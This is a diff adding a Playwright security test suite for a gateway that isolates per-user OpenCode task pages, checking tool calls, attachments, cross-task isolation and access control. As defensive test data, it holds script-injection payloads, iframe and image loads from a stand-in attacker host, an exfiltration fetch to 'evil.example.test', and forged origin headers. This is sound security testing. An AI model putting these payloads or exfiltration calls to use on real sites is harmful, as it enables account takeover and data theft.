@@ -1,0 +1,242 @@
+import assert from 'node:assert/strict'
+import fs from 'node:fs'
+import https from 'node:https'
+import { chromium } from 'playwright-core'
+import * as lab from './stand-ins.mjs'
+
+const [A, B, HOSTILE, SLEEPING, CLOSING] = ['a', 'b', 'c', 'd', 'e'].map((c) => 't00000000000' + c)
+const opencode = { host: process.env.OPENCODE, port: 4096 }
+const at = (host, path = '/') => `https://${host}.${lab.BASE}${path}`
+const actorOf = (id) => lab.actors.get(`${id}-${lab.commit}`)
+const routedTo = (id) => lab.routed.filter((q) => q.headers['ate-target-actor'] === `a/${id}-${lab.commit}`)
+const sleep = (ms) => new Promise((ok) => setTimeout(ok, ms))
+async function until(what, ok, seconds = 15) {
+  for (const end = Date.now() + seconds * 1000; Date.now() < end; await sleep(100)) if (await ok()) return
+  assert.fail(`not in ${seconds} s: ${what}`)
+}
+
+const lastUser = (body) => JSON.stringify(body.messages.filter((m) => m.role === 'user').at(-1).content)
+lab.model.scenarios = [
+  ['call the shell', [{ tool: 'shell', input: { command: 'printf "two\\n" >>file.txt', description: 'Add a line' } }, { content: 'The file has two lines.' }]],
+  // The model gets the path of a text file and reads it with a tool.
+  ['read the note', [
+    { tool: 'read', input: (body) => ({ path: /\/tmp\/opencode\/uploads\/[^"\\\s`]+/.exec(lastUser(body))?.[0] ?? 'missing' }) },
+    { content: (body) => (/NOTE-TEXT/.test(JSON.stringify(body.messages)) ? 'the note arrived' : `no note: ${JSON.stringify(body.messages.slice(-3))}`) },
+  ]],
+  ['look at the image', [{ content: (body) => (/data:image\/png;base64/.test(lastUser(body)) ? 'the image arrived' : 'no image') }]],
+  ['be hostile', [{ content: `hostile answer <script>document.title='OWNED'</script><img src="https://evil.example.test:9443/img"> ![x](https://evil.example.test:9443/markdown)\n\n<iframe src="https://evil.example.test:9443/frame"></iframe>\n\n\`\`\`html\n<script>document.title='OWNED'</script>\n\`\`\`\n` }]],
+]
+for (const id of [A, B, SLEEPING, CLOSING]) lab.open(id, 'ann', opencode)
+lab.open(HOSTILE, 'ann', lab.hostile)
+await lab.start()
+
+// A client that is not a browser, so it can send any header.
+const status = (user, host, path = '/', { method = 'GET', headers = {} } = {}) => new Promise((ok, no) =>
+  https.request({ host: '127.0.0.1', path, method, rejectUnauthorized: false, headers: { host: `${host}.${lab.BASE}`, cookie: `login=${user}`, ...headers } }, (r) => { r.resume(); ok(r.statusCode) }).on('error', no).end())
+
+const authorization = 'Basic b3BlbmNvZGU6cHc='
+await until('OpenCode has its model', () => fetch(`http://${opencode.host}:${opencode.port}/api/model`, { headers: { authorization } }).then(async (r) => (await r.text()).includes('mock'), () => false), 60)
+const browser = await chromium.launch({ args: ['--host-resolver-rules=MAP *.example.test 127.0.0.1', '--ignore-certificate-errors', '--no-sandbox'] })
+async function login(user) {
+  const context = await browser.newContext({ viewport: { width: 1400, height: 900 } })
+  await context.addCookies([{ name: 'login', value: user, domain: `.${lab.BASE}`, path: '/', secure: true, httpOnly: true }])
+  return context
+}
+const ann = await login('ann')
+await until('the gate reads the records', async () => (await status('ann', A)) === 200, 30)
+
+async function openTask(id, context = ann) {
+  const page = await context.newPage()
+  page.hosts = new Set()
+  page.errors = []
+  page.on('request', (q) => page.hosts.add(new URL(q.url()).host))
+  page.on('response', async (r) => { if (r.status() >= 500) console.log(`${r.status()} ${r.request().method()} ${r.url()} ${await r.text().catch(() => '')}`.slice(0, 500)) })
+  page.on('pageerror', (e) => page.errors.push(String(e)))
+  await page.goto(at(id))
+  // The UI refuses a prompt until it has read the models.
+  await page.getByRole('button', { name: 'Choose model: mock' }).waitFor({ state: 'attached', timeout: 60000 })
+  return page
+}
+// The UI draws on a canvas. Its accessibility tree holds the controls, which no mouse can hit.
+const press = (page, role, name) => page.getByRole(role, { name }).first().evaluate((e) => e.click(), null, { timeout: 30000 })
+const shows = (page, text, timeout = 60000) =>
+  page.getByText(text).first().waitFor({ state: 'attached', timeout }).catch(async (e) => {
+    await page.screenshot({ path: '/out/failed.png' })
+    throw new Error(`${e.message}\nThe page shows: ${(await page.evaluate(() => document.body.innerText)).replaceAll('\n', ' ').slice(0, 600)}`)
+  })
+// Until the UI has applied its location, it opens a session with no directory and OpenCode answers 500. The UI asks for
+// the branch of the directory that it applied, and this button of a new session then shows it.
+const sayFirst = async (page, text) => {
+  await page.getByRole('button', { name: 'task-branch' }).waitFor({ state: 'attached', timeout: 60000 })
+  await say(page, text)
+}
+async function say(page, text) {
+  await page.keyboard.type(text)
+  await page.keyboard.press('Enter')
+}
+async function attach(page, file) {
+  await press(page, 'button', 'Add images and files')
+  const chooser = page.waitForEvent('filechooser')
+  await press(page, 'menuitem', 'Images and files')
+  await (await chooser).setFiles(file)
+  await sleep(1000)
+}
+
+const tests = {
+  async 'a session has tool calls, a permission question, a diff and attachments'() {
+    const page = await openTask(A)
+    await sayFirst(page, 'call the shell')
+    await shows(page, 'Run this command?')
+    let diff = ''
+    page.on('response', async (r) => { if (r.url().includes('/api/vcs/diff')) diff += await r.text().catch(() => '') })
+    await press(page, 'button', 'Approval options')
+    await press(page, 'menuitem', 'Allow once')
+    await shows(page, 'The file has two lines.')
+    await press(page, 'button', 'Toggle review')
+    await press(page, 'button', /^Review/)
+    await until('the diff arrives', () => diff.includes('+two'), 60)
+    await shows(page, 'file.txt')
+    fs.writeFileSync('/tmp/note.txt', 'NOTE-TEXT')
+    await attach(page, '/tmp/note.txt')
+    await say(page, 'read the note')
+    await shows(page, 'the note arrived')
+    fs.writeFileSync('/tmp/dot.png', Buffer.from('iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==', 'base64'))
+    await attach(page, '/tmp/dot.png')
+    await say(page, 'look at the image')
+    await shows(page, 'the image arrived')
+    await page.screenshot({ path: '/out/session.png' })
+    assert.deepEqual([...page.hosts].filter(Boolean), [`${A}.${lab.BASE}`])
+    assert.deepEqual(page.errors, [])
+  },
+
+  async 'HTML, SVG, a redirect, a cookie, a service worker and chat text of a hostile actor have no effect'() {
+    const attack = async (host) => {
+      const context = await login('ann')
+      const seen = {}
+      for (const path of ['page.html', 'pic.svg', 'go']) {
+        const page = await context.newPage()
+        const before = lab.attacker.length
+        await page.goto(at(host, `/api/fs/read/${path}`), { waitUntil: 'load' }).catch(() => {})
+        await sleep(500)
+        seen[path] = lab.attacker.length > before
+        await page.close()
+      }
+      const page = await context.newPage()
+      await page.goto(at(host))
+      seen.worker = await page.evaluate(() => navigator.serviceWorker.register('/api/fs/read/sw.js').then(() => true, () => false))
+      seen.workerWide = await page.evaluate(() => navigator.serviceWorker.register('/api/fs/read/sw.js', { scope: '/' }).then(() => true, () => false))
+      seen.redirect = await page.evaluate(() => fetch('/api/fs/read/go', { mode: 'no-cors' }).then((r) => r.type === 'opaque' || r.redirected, () => false))
+      seen.cookie = (await context.cookies()).some((c) => c.name === 'planted')
+      await context.close()
+      return seen
+    }
+    const none = { 'page.html': false, 'pic.svg': false, go: false, worker: false, workerWide: false, redirect: false, cookie: false }
+    const all = Object.fromEntries(Object.keys(none).map((k) => [k, true]))
+    assert.deepEqual(await attack('direct'), all, 'without the gate each attack must work, or this test sees nothing')
+    lab.attacker.length = 0
+    assert.deepEqual(await attack(HOSTILE), none)
+    const page = await openTask(HOSTILE)
+    await sayFirst(page, 'be hostile')
+    await shows(page, /hostile answer/)
+    await sleep(1500)
+    assert.notEqual(await page.title(), 'OWNED')
+    assert.equal(page.frames().length, 1)
+    // A script that got into the page can send nothing out.
+    assert.equal(await page.evaluate(() => fetch('https://evil.example.test:9443/exfil', { mode: 'no-cors' }).then(() => 'sent', () => 'blocked')), 'blocked')
+    assert.deepEqual(lab.attacker, [])
+  },
+
+  async 'a page of task A cannot call task B of the same user'() {
+    const page = await openTask(A)
+    const other = await openTask(B)
+    await other.close()
+    // The closed page of B can still have requests on their way, so the requests of the other pages carry a mark.
+    const got = await page.evaluate(async (b) => {
+      const outcome = (p) => p.then((r) => (r.ok ? 'read' : r.type), () => 'blocked')
+      const load = (tag, src) => new Promise((ok) => {
+        const e = Object.assign(document.createElement(tag), { src, onload: () => ok('loaded'), onerror: () => ok('blocked') })
+        document.body.append(e)
+        setTimeout(() => ok('blocked'), 1500)
+      })
+      return Promise.all([
+        outcome(fetch(b + '/api/session?foreign')), outcome(fetch(b + '/api/session?foreign', { method: 'POST', body: '{}' })),
+        outcome(fetch(b + '/api/session?foreign', { method: 'POST', mode: 'no-cors', body: '{}' })), load('img', b + '/api/info?foreign'), load('script', b + '/api/info?foreign'),
+        new Promise((ok) => { const w = new WebSocket(b.replace('https', 'wss') + '/api/event?foreign'); w.onopen = () => ok('open'); w.onerror = () => ok('blocked') }).catch(() => 'blocked'),
+      ])
+    }, at(B, ''))
+    assert.deepEqual([...new Set(got)], ['blocked'])
+    // The page policy blocks those. A site with no policy of its own gets no further: the gate refuses it.
+    const free = await ann.newPage()
+    await free.goto(at('direct', '/api/fs/read/plain.html'))
+    const bare = await free.evaluate(async (b) => {
+      const r = []
+      for (const init of [{}, { credentials: 'include' }, { credentials: 'include', mode: 'no-cors' }, { method: 'POST', credentials: 'include', mode: 'no-cors', body: '{}' }])
+        r.push(await fetch(b + '/api/session?foreign', init).then((x) => x.type, () => 'blocked'))
+      r.push(await new Promise((ok) => { const w = new WebSocket(b.replace('https', 'wss') + '/api/event?foreign'); w.onopen = () => ok('open'); w.onerror = () => ok('blocked') }))
+      return r
+    }, at(B, ''))
+    assert.ok(!bare.includes('open') && !bare.includes('cors') && !bare.includes('basic'), String(bare))
+    assert.deepEqual(routedTo(B).filter((r) => r.path.includes('foreign')), [], 'a request of another page reached actor B')
+  },
+
+  async 'a second user gets 403 and the actor stays suspended'() {
+    actorOf(SLEEPING).state = lab.SUSPENDED
+    for (const path of ['/', '/app.js', '/api/session', '/api/project']) assert.equal(await status('bob', SLEEPING, path), 403, path)
+    const forged = { origin: at(SLEEPING, ''), 'sec-fetch-site': 'same-origin', 'sec-fetch-dest': 'empty' }
+    assert.equal(await status('bob', SLEEPING, '/api/session', { method: 'POST', headers: forged }), 403)
+    assert.equal(actorOf(SLEEPING).state, lab.SUSPENDED)
+    assert.equal(routedTo(SLEEPING).length, 0)
+    // The user of the task wakes it with a visit.
+    const page = await openTask(SLEEPING)
+    assert.equal(actorOf(SLEEPING).state, lab.RUNNING)
+    // On the next visit, the service worker of the UI answers the page and the gate does not see it.
+    await page.evaluate(() => navigator.serviceWorker.ready.then(() => true))
+    await page.close()
+    actorOf(SLEEPING).state = lab.SUSPENDED
+    lab.cut(actorOf(SLEEPING))
+    const again = await openTask(SLEEPING)
+    assert.ok(await again.evaluate(() => performance.getEntriesByType('navigation')[0].workerStart > 0), 'the page came from the service worker')
+    assert.equal(actorOf(SLEEPING).state, lab.RUNNING)
+  },
+
+  async 'an open tab does not wake its actor, and a closed task ends its open stream'() {
+    const page = await openTask(CLOSING)
+    const actor = actorOf(CLOSING)
+    await sayFirst(page, 'hello')
+    await shows(page, 'pong')
+    // The page loads its plugins late, one file after the other.
+    let sent = 0
+    page.on('request', () => sent++)
+    await until('the page has loaded', async () => { const n = sent; await sleep(10000); return sent === n }, 90)
+    const refused = []
+    page.on('response', (r) => { if (r.status() === 503) refused.push(new URL(r.url()).pathname) })
+    actor.state = lab.SUSPENDED
+    lab.cut(actor)
+    await until('the tab tries to connect again, twice', () => refused.filter((p) => p === '/api/event').length > 1 || actor.state !== lab.SUSPENDED, 90)
+    assert.equal(actor.state, lab.SUSPENDED, `woken by ${routedTo(CLOSING).at(-1)?.method} ${routedTo(CLOSING).at(-1)?.path}`)
+    actor.state = lab.RUNNING
+    await until('the tab connects again', () => lab.streams(actor) > 0, 90)
+    lab.close(CLOSING)
+    await until('the stream ends', () => lab.streams(actor) === 0, 4)
+    const before = routedTo(CLOSING).length
+    actor.state = lab.SUSPENDED
+    const codes = await Promise.all(Array.from({ length: 100 }, () => page.evaluate(() => fetch('/api/session', { method: 'POST', body: '{}' }).then((r) => r.status))))
+    assert.deepEqual([...new Set(codes)], [404])
+    assert.equal(routedTo(CLOSING).length, before)
+    assert.equal(actor.state, lab.SUSPENDED)
+  },
+}
+
+// The first one draws the most, and a CI runner has 4 cores. All tasks share one OpenCode, and in the last one no event
+// of another scenario may reach the tab. So these two run alone.
+const [first, ...others] = Object.values(tests)
+const last = others.pop()
+const results = []
+for (const group of [[first], others, [last]]) {
+  results.push(...(await Promise.allSettled(group.map((test) => test()))))
+  await Promise.all(ann.pages().map((page) => page.close()))
+}
+Object.keys(tests).forEach((name, i) => console.log(results[i].status === 'fulfilled' ? `ok: ${name}` : `FAIL: ${name}\n${results[i].reason.stack}`))
+const leaked = lab.routed.filter(({ headers: h }) => h.cookie || h['x-auth-request-user'] || h.authorization !== authorization)
+console.log(leaked.length ? `FAIL: ${leaked.length} requests carried a cookie or a login header to an actor` : `ok: none of ${lab.routed.length} requests carried a cookie or a login header to an actor`)
+process.exit(leaked.length || results.some((r) => r.status === 'rejected') ? 1 : 0)
